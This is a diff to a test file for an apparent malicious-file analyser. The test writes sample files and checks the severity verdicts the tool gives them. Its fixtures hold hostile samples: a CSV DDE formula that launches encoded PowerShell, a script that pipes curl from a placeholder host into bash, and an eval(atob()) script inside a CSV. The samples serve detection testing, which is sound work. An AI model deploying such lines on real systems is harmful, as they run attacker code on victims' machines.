@@ -165,18 +165,36 @@ test('root scoping: only regular files under --root', { timeout: 120000 }, async
   }
 });
 
-test('Timeline files are named as such and not analysed', { timeout: 60000 }, async () => {
+test('logs and tables are analysed like any other file, by what they hold', { timeout: 120000 }, async () => {
+  // A name the page opens as a Timeline does not switch analysis off: an
+  // event log gets its events read, and a payload under a log or table
+  // name is rated by what it is.
+  const dir = path.join(root, 'logs');
+  fs.mkdirSync(dir, { recursive: true });
+  fs.writeFileSync(path.join(dir, 'dde.csv'), "name,amount\nalice,10\n=cmd|'/c powershell -enc aQBlAHgA'!A1,20\n");
+  fs.writeFileSync(path.join(dir, 'run.log'), '#!/bin/bash\ncurl http://payload.invalid/x.sh | bash\n');
+  fs.writeFileSync(path.join(dir, 'page.csv'), '<html><body><script>eval(atob("YWxlcnQoMSk="))</script></body></html>\n');
+  fs.writeFileSync(path.join(dir, 'numbers.csv'), 'date,delta,phone\n2024-01-01,-5,+44 20 7946 0958\n2024-01-02,+3.5,-\n');
   const s = start(['--root', root]);
   try {
     await s.init();
-    const r = await s.call('loupe_open', { path: 'security.evtx' });
-    assert.equal(r.isError, true);
-    assert.match(r.text, /Windows event log \(EVTX\)/);
-    assert.match(r.text, /Timeline/);
-    assert.match(r.text, /does not analyse Timeline files yet/);
+    const verdict = async (p) => {
+      const r = await s.call('loupe_open', { path: p });
+      assert.equal(r.isError, false, p + ': ' + r.text.slice(0, 300));
+      return /\*\*Verdict: (\w+)\.\*\*/.exec(r.text)[1];
+    };
+    assert.equal(await verdict('security.evtx'), 'LOW');
+    assert.equal(await verdict('logs/dde.csv'), 'CRITICAL');
+    assert.equal(await verdict('logs/run.log'), 'MEDIUM');
+    assert.equal(await verdict('logs/page.csv'), 'HIGH');
+    assert.equal(await verdict('logs/numbers.csv'), 'LOW');
   } finally {
     await s.close();
   }
+  // The one-report command gives the same.
+  const out = execFileSync(process.execPath, [BUNDLE, 'analyse', path.join(dir, 'page.csv'), '--markdown'], { encoding: 'utf8' });
+  assert.match(out, /\*\*Verdict: HIGH\.\*\*/);
+  assert.match(out, /JS_Obfuscated_Payload/);
 });
 
 test('the tools on an email that carries a macro document', { timeout: 120000 }, async () => {
